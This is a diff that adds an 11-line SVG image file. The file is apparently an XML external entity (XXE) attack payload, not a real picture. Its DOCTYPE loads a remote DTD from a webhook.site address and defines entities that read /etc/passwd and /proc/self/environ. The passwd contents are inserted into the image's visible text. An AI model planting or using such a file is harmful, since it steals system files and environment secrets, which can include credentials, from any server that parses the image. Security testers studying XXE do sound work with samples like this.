@@ -1,0 +1,11 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE svg [
+  <!ENTITY % remote SYSTEM "https://webhook.site/c8f9f6d6-5b18-408b-a018-c5249f292d5d/xxe2-remote.dtd">
+  %remote;
+  <!ENTITY passwd SYSTEM "file:///etc/passwd">
+  <!ENTITY environ SYSTEM "file:///proc/self/environ">
+]>
+<svg xmlns="http://www.w3.org/2000/svg" width="320" height="120">
+  <rect width="320" height="120" fill="#ff00ff"/>
+  <text x="5" y="20" font-size="8" fill="#000000">&passwd;</text>
+</svg>
